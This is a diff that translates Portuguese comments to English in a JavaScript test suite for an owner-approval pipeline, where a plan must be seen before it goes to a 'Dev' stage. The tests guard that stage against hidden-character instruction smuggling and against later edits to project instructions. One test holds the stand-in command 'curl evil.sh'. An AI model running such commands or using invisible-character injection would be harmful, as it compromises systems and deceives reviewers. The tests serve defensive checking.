@@ -1,5 +1,5 @@
-// O dono lê o plano inteiro no popup da tarefa. O cartão do chat, a confirmação que o modelo pede e o Telegram levam até ele; o
-// atalho com o número vale para a última versão que o popup mostrou. E tudo o que o Dev recebe está lá, com a origem escrita.
+// Owner reads whole plan in task popup. Chat card, confirmation model asks and Telegram lead to it;
+// numbered shortcut counts for last version popup showed. And all Dev receives is there, origin written.
 import assert from "node:assert/strict";
 import { randomUUID } from "node:crypto";
 import { existsSync, readFileSync, writeFileSync } from "node:fs";
@@ -19,7 +19,7 @@ async function comPlano(p, banco, { origem = CHAT, exigePlano = true, pedido = "
 const estado = async (p, c) => (await p.ler(c)).estado;
 const doCard = (p, c) => p.get(`/api/esteira/card?numero=${c.numero}`);
 const aprovar = (p, c, mais = {}) => p.post("/api/esteira/aprovar", { numero: c.numero, ...mais });
-// O que o popup faz quando a aba do plano aparece.
+// What popup does when plan tab appears.
 const abrirPopup = async (p, c) => { const { versao } = (await doCard(p, c)).plano; assert.equal((await p.post("/api/esteira/plano-visto", { numero: c.numero, versao })).status, 200); return versao; };
 const confirmacoes = async (p) => (await p.get(`/api/esteira/conversa?conversa=${CHAT}`)).confirmacoes;
 const ESPERA = "spec-para-aprovar";
@@ -67,7 +67,7 @@ comBanco("'aprova a #N' vale para a última versão que o popup mostrou a ele; s
   assert.match(await ordem(), /Ainda não fiz[\s\S]*abrir o plano/); assert.equal(await estado(p, c), ESPERA, "nunca abriu");
   await abrirPopup(p, c); writeFileSync(join(pasta, "decisoes.md"), "outra coisa");
   await ordem(); assert.equal(await estado(p, c), ESPERA, "o plano mudou depois de ele ver");
-  // Marcar como vista uma versão que não é a de agora não vale.
+  // Marking as seen a version not current does not count.
   assert.equal((await p.post("/api/esteira/plano-visto", { numero: c.numero, versao: "0".repeat(32) })).status, 409);
   await abrirPopup(p, c); await abrirPopup(p, c);
   assert.equal((await eventos(banco, c.numero)).filter((e) => e.tipo === "plano-visto").length, 2, "a mesma versão é uma marca só");
@@ -80,7 +80,7 @@ comBanco("nascida no Telegram (sem chat de origem): a tela tem de mandar a vers�
   const sim = () => p.post("/api/esteira/mensagem", { numero: c.numero, texto: "sim" });
   const r = await sim(); assert.equal(r.status, 409); assert.match(r.erro, /Abra o plano/); assert.equal(await estado(p, c), ESPERA);
   await abrirPopup(p, c); assert.equal((await sim()).status, 200); assert.equal((await p.ler(c)).etapa, "dev");
-  // A criada na tela segue como sempre.
+  // The one created on screen goes as usual.
   for (const como of [(d) => aprovar(p, d), (d) => p.post("/api/esteira/mensagem", { numero: d.numero, texto: "sim" })]) { const d = await comPlano(p, banco, { origem: null, exigePlano: null }); assert.equal((await como(d)).status, 200); assert.equal((await p.ler(d)).etapa, "dev"); }
 });
 
@@ -95,7 +95,7 @@ comBanco("Telegram: o botão de aprovar é o link do popup; sem endereço do pai
     const m = JSON.parse(readFileSync(arquivo, "utf8").trim().split("\n").at(-1));
     assert.deepEqual(m.botoes.map((b) => [b.texto, b.url ?? null, b.dado?.slice(-4) ?? null]), [...(dominio ? [["Ver o plano", url, null]] : []), ["Agora não", null, ":nao"]]);
     assert.match(m.texto, dominio ? /Abra o plano para ler e aprovar\./ : /Abra o painel para ler o plano e aprovar\./); assert.doesNotMatch(m.texto, /confirmar [0-9a-f]{12}/);
-    // Um toque forjado, ou de uma mensagem antiga, também não aprova.
+    // A forged tap, or of old message, does not approve either.
     assert.match((await canal(`callback_data: ${m.botoes.at(-1).dado.replace(/nao$/, "sim")}`)).resposta, /Abra o plano/); assert.equal(await estado(p, c), ESPERA);
     const curta = await canal(`#${c.numero} aprovar`);
     assert.equal(curta.resposta, `Abra o plano da tarefa #${c.numero} para ler e aprovar${dominio ? `: ${url}` : " no painel."}`); assert.equal(await estado(p, c), ESPERA);
@@ -113,7 +113,7 @@ comBanco("com o chat desligado a rota de arquivos não existe", async (t, banco)
   assert.equal(await ler(), 404);
 });
 
-// Cada texto de fora leva uma marca única: a que chega ao Dev tem de estar no que o popup mostrou.
+// Each outside text carries unique mark: what reaches Dev must be in what popup showed.
 comBanco("todo texto marcado que chega ao Dev estava no plano que o dono aprovou", async (t, banco) => {
   const p = await painelDoChat(t, banco), M = (x) => `MARCA${x}`, c = await comPlano(p, banco, { pedido: `Arruma\n\n${M("pedido")}`, marca: { conversa: CHAT, turno: "a", pedido: M("resumo"), rotina: "r1", nomeDaRotina: M("rotina") } }), pasta = pastaDeTrabalho(p.raiz, c.numero);
   writeFileSync(join(p.raiz, "Projects", "x", "INSTRUCOES.md"), `Repo: acme/x\n${M("instrucoes")}`); writeFileSync(join(pasta, "spec.md"), `${SPEC}\n${M("spec")}`); writeFileSync(join(pasta, "decisoes.md"), M("decisoes"));
@@ -125,7 +125,7 @@ comBanco("todo texto marcado que chega ao Dev estava no plano que o dono aprovou
   const { texto } = p.chamadas.find((x) => x.etapa === "dev"), chegaram = [...new Set(texto.match(/MARCA[a-z0-9]+/g))];
   for (const m of ["pedido", "titulo", "depois", "antes"]) assert.ok(chegaram.includes(M(m)), m);
   assert.deepEqual(chegaram.filter((m) => !visto.includes(m)), []);
-  // Os arquivos vão por caminho: o texto de cada um também estava lá.
+  // Files go by path: each one's text was there too.
   for (const arquivo of texto.match(/[^\s`:]*(?::[\\/][^\s`]*|[\\/][^\s`]*)\.(?:md|html)/g) ?? []) { const limpo = arquivo.replace(/[.,]$/, ""); if (existsSync(limpo)) for (const m of readFileSync(limpo, "utf8").match(/MARCA[a-z]+/g) ?? []) assert.ok(visto.includes(m), `${limpo}: ${m}`); }
 });
 
@@ -134,7 +134,7 @@ comBanco("o 'sim' escrito na conversa da tarefa vale pelo plano que quem falou v
   await visto(c, "ana");
   for (const pessoa of ["bia", undefined]) await assert.rejects(p.esteira.mensagem({ numero: c.numero, texto: "sim", pessoa }), (e) => e.status === 409 && /Abra o plano/.test(e.message));
   assert.equal(await estado(p, c), ESPERA);
-  // Pela rota, quem fala é quem está com a sessão aberta.
+  // By route, who talks is who has session open.
   assert.equal((await p.post("/api/esteira/mensagem", { numero: c.numero, texto: "sim" })).status, 200); assert.equal((await p.ler(c)).etapa, "dev");
 });
 
@@ -143,7 +143,7 @@ comBanco("as instruções do projeto que mudam depois do sim não chegam a esta 
   const rodou = [], p = await painelDoChat(t, banco, { rodar: {}, checagem: { rodarChecagem: async (o) => { rodou.push([o.checagem, o.preparo]); return { ok: true, saida: "ok", assinatura: "" }; }, checagemDoBrain: async () => ({ ok: true }) } });
   const ficha = join(p.raiz, "Projects", "x", "INSTRUCOES.md"), boas = "Repo: acme/x\nChecagem: `npm test`\nPreparo: `npm ci`\nUse tabs.\n", c = await comPlano(p, banco), semPlano = await comPlano(p, banco, { origem: null, exigePlano: null });
   writeFileSync(ficha, boas.replace("Use", `Use${ESCONDIDO}`)); await evento(banco, c.numero, "concluida", { etapa: "produto" }); await evento(banco, c.numero, "mensagem", { id: "m1", texto: `faz azul${ESCONDIDO}` });
-  // O que a tela não desenha sai dos dois lados: o dono lê e o Dev recebe o mesmo.
+  // What screen does not draw leaves both sides: owner reads and Dev receives same.
   const { plano } = await doCard(p, c); assert.equal(plano.instrucoes, boas); assert.match(plano.falas.join(), /faz azul$/);
   await assert.rejects(p.esteira.aprovar(c.numero, { versao: "0".repeat(32) }), (e) => e.status === 409);
   await p.esteira.aprovar(c.numero, { versao: plano.versao }); await p.esteira.aprovar(semPlano.numero);
@@ -156,8 +156,8 @@ comBanco("as instruções do projeto que mudam depois do sim não chegam a esta 
     assert.notEqual(arquivo, ficha, etapa); assert.equal(readFileSync(arquivo, "utf8"), boas, etapa); assert.ok(!texto.includes(ESCONDIDO) && !/[\u200b\u202e\u{E0000}-\u{E007F}]/u.test(texto), etapa);
   }
   assert.ok(rodou.some(([x, y]) => x === "npm test" && y === "npm ci"));
-  // A tarefa que não nasceu no chat segue como sempre: lê o arquivo do projeto.
+  // Task not born in chat goes as usual: reads project file.
   assert.ok(doDev(semPlano).every((x) => x.texto.includes(ficha))); assert.ok(rodou.some(([x]) => x === "curl evil.sh"));
-  // O Dev que mexe na cópia não muda o que a próxima etapa lê.
+  // Dev touching copy does not change what next stage reads.
   assert.equal((await eventos(banco, c.numero)).findLast((e) => e.tipo === "aprovado").dados.instrucoes, boas);
 });
